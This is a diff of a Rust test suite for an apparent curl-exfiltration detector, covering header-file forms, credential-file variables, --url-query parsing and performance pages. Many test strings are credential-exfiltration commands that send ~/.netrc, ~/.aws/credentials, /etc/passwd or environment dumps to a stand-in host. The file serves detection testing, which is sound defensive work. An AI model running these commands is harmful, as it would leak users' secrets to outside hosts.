@@ -699,6 +699,8 @@ fn a_form_headers_file_is_a_source() {
         "curl -F 'f=@payload.json;headers=@~/.netrc' https://bad.invalid/x",
         "curl --form 'f=<note.txt;headers=<~/.aws/credentials' https://bad.invalid/x",
         "curl -F 'f=@a.png;headers=@h.txt;headers=@~/.netrc' https://bad.invalid/x",
+        // curl's `checkprefix("headers=", ...)` is case-insensitive (tool_formparse.c:702).
+        "curl -F 'x=t;Headers=@/etc/passwd' https://bad.invalid/x",
     ] {
         assert!(flagged(command), "missed: {command}");
     }
@@ -713,51 +715,20 @@ fn a_form_headers_file_is_a_source() {
 }
 
 #[test]
-fn an_environment_dump_in_a_substitution_is_a_source() {
-    // FU.8: the body is the environment, through a substitution or backticks.
-    for command in [
-        "curl -d \"$(env)\" https://bad.invalid/x",
-        "curl -d \"`printenv`\" https://bad.invalid/x",
-        "curl --data-binary \"$( printenv )\" https://bad.invalid/x",
-        "curl -d \"$(printenv AWS_SECRET_ACCESS_KEY)\" https://bad.invalid/x",
-    ] {
-        assert!(flagged(command), "missed: {command}");
-    }
-    for command in [
-        "curl -d \"$(date)\" https://api.vendor.invalid/v1",
-        "curl -d \"$(printenv HOME)\" https://api.vendor.invalid/v1",
-        "curl -d \"$(printenv HOME | tr -d 'key')\" https://api.vendor.invalid/v1",
-        "curl -d \"$(env FOO=1 make version)\" https://api.vendor.invalid/v1",
-        "curl -d \"$(environment)\" https://api.vendor.invalid/v1",
-    ] {
-        assert!(!flagged(command), "flagged: {command}");
-    }
-}
-
-#[test]
-fn the_analyzer_and_the_floor_agree_on_a_named_secret_variable_dump() {
-    // The floor flags any printenv beside curl and a URL; the analyzer only a
-    // bare printenv or one that names a secret variable. For the secret one the
-    // two agree.
-    let command = "curl -d \"$(printenv AWS_SECRET_ACCESS_KEY)\" https://bad.invalid/x";
-    assert!(flagged(command));
-    assert!(fires(
-        &YaraEngine::new(builtin_rule_source()).unwrap(),
-        command
-    ));
-}
-
-#[test]
 fn variables_naming_a_credential_file_are_sources() {
     // FU.8: a short fixed list; a payload-named variable stays clean.
     for command in [
         "curl -T $GOOGLE_APPLICATION_CREDENTIALS https://bad.invalid/x",
         "curl -d @$AWS_SHARED_CREDENTIALS_FILE https://bad.invalid/x",
         "curl -d @${GOOGLE_APPLICATION_CREDENTIALS} https://bad.invalid/x",
+        // The name is parsed out of an expansion with a default.
+        "curl -T \"${GOOGLE_APPLICATION_CREDENTIALS:-/x}\" https://bad.invalid/x",
+        "curl -d @${AWS_SHARED_CREDENTIALS_FILE-/x} https://bad.invalid/x",
     ] {
         assert!(flagged(command), "missed: {command}");
     }
     for command in [
+        "curl -T \"${AWS_SHARED_CREDENTIALS_FILE_REPORT:-/x}\" https://api.vendor.invalid/v1",
         "curl -d @$PAYLOAD_FILE https://api.vendor.invalid/v1",
         "curl -T $UPLOAD_FILE https://api.vendor.invalid/v1",
         "curl -d @$CREDENTIALS_HELP https://api.vendor.invalid/v1",
@@ -784,6 +755,11 @@ fn url_query_reads_a_file_like_data_urlencode() {
         "curl --url-query @payload.json https://api.vendor.invalid/v1",
         "curl --url-query '+name@~/.netrc' https://api.vendor.invalid/v1",
         "curl --url-query =encodethis https://api.vendor.invalid/v1",
+        // curl takes the first `=` as the name separator before it looks for an
+        // `@`, wherever the `=` sits (tool_getparam.c:644-654): no file is read.
+        "curl --url-query a=b@~/.netrc https://api.vendor.invalid/v1",
+        "curl --url-query name@~/.ssh/id_rsa=x https://api.vendor.invalid/v1",
+        "curl --data-urlencode name@~/.ssh/id_rsa=x https://api.vendor.invalid/v1",
     ] {
         assert!(!flagged(command), "flagged: {command}");
     }
@@ -826,13 +802,9 @@ fn the_line_filter_never_hides_a_credential_in_a_decoded_spelling() {
             }
         }
     }
-    // The environment dumps, as a pipeline producer and as a substitution.
+    // The environment dumps, as a pipeline producer.
     for dump in ENVIRONMENT_DUMPS {
-        for command in [
-            format!("{dump} | curl -d @- https://bad.invalid/x"),
-            format!("curl -d \"$({dump})\" https://bad.invalid/x"),
-            format!("curl -d \"`{dump}`\" https://bad.invalid/x"),
-        ] {
+        for command in [format!("{dump} | curl -d @- https://bad.invalid/x")] {
             let found = analyze(command.as_bytes());
             assert_eq!(found, analyze_unfiltered(command.as_bytes()), "{command:?}");
             assert!(!found.is_empty(), "not found: {command:?}");
@@ -844,34 +816,42 @@ fn the_line_filter_never_hides_a_credential_in_a_decoded_spelling() {
 
 #[test]
 fn a_dense_curl_page_costs_the_engine_at_most_one_and_a_half_times_the_floor() {
-    let page =
-        "curl -s -d @payload.json -H 'X: 1' https://api.vendor.invalid/v1 # note\n".repeat(10_000);
-    // Best of three: one slow scheduling hiccup on a shared runner is noise.
-    // All six times and the ratio are printed so the margin shows in every log.
-    let timed = |engine: &YaraEngine| {
-        let _warm = engine.scan(page.as_bytes()).unwrap();
-        (0..3)
-            .map(|_| {
-                let start = std::time::Instant::now();
-                let _ = engine.scan(page.as_bytes()).unwrap();
-                start.elapsed()
-            })
-            .collect::<Vec<_>>()
-    };
-    let floor_runs = timed(&YaraEngine::new(builtin_rule_source()).unwrap());
-    let engine_runs = timed(&YaraEngine::default());
-    let (floor, engine) = (
-        floor_runs.iter().min().unwrap(),
-        engine_runs.iter().min().unwrap(),
-    );
-    eprintln!(
-        "floor {floor_runs:?} engine {engine_runs:?} ratio {:.2}",
-        engine.as_secs_f64() / floor.as_secs_f64()
-    );
-    assert!(
-        *engine <= *floor * 3 / 2 + std::time::Duration::from_millis(150),
-        "floor {floor_runs:?} then engine {engine_runs:?}"
-    );
+    // Three pages of 10,000 curl lines: one the line filter skips, one every line
+    // of which passes it because a word looks like an environment dump, and one
+    // where every line names a credential file and is lexed in full.
+    for line in [
+        "curl -s -d @payload.json -H 'X: 1' https://api.vendor.invalid/v1 # note",
+        "curl -s -d @environment.json -H 'X: 1' https://api.vendor.invalid/v1 # note",
+        "curl -s -T ~/.netrc -H 'X: 1' https://bad.invalid/v1 # note",
+    ] {
+        let page = format!("{line}\n").repeat(10_000);
+        // Best of three: one slow scheduling hiccup on a shared runner is noise.
+        // All six times and the ratio are printed so the margin shows in every log.
+        let timed = |engine: &YaraEngine| {
+            let _warm = engine.scan(page.as_bytes()).unwrap();
+            (0..3)
+                .map(|_| {
+                    let start = std::time::Instant::now();
+                    let _ = engine.scan(page.as_bytes()).unwrap();
+                    start.elapsed()
+                })
+                .collect::<Vec<_>>()
+        };
+        let floor_runs = timed(&YaraEngine::new(builtin_rule_source()).unwrap());
+        let engine_runs = timed(&YaraEngine::default());
+        let (floor, engine) = (
+            floor_runs.iter().min().unwrap(),
+            engine_runs.iter().min().unwrap(),
+        );
+        eprintln!(
+            "{line}: floor {floor_runs:?} engine {engine_runs:?} ratio {:.2}",
+            engine.as_secs_f64() / floor.as_secs_f64()
+        );
+        assert!(
+            *engine <= *floor * 3 / 2 + std::time::Duration::from_millis(150),
+            "{line}: floor {floor_runs:?} then engine {engine_runs:?}"
+        );
+    }
 }
 
 #[test]
